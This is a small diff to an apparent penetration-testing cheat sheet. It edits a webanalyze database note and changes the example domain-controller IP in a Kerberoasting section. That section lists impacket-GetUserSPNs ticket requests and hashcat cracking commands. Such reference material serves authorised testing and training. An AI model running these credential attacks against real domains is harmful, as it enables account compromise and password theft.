@@ -111,8 +111,8 @@ webanalyze (Single):
 webanalyze (Multiple):
   webanalyze -hosts urls.txt -output json > tech.json
 
-webanalyze (Update DB):
-  webanalyze -update
+webanalyze database:
+  pinned at image build time; rebuild the web image to update it
 
 Extract Technologies:
   jq -r ".matches[].app_name" tech.json | sort -u'
@@ -184,7 +184,7 @@ gobuster:
             CONTENT='=== KERBEROASTING ===
 
 Request Service Tickets:
-  impacket-GetUserSPNs domain.local/user:password -dc-ip 10.10.10.10 -request
+  impacket-GetUserSPNs domain.local/user:password -dc-ip 192.0.2.10 -request
 
 Crack Tickets:
   hashcat -m 13100 tickets.txt wordlist.txt
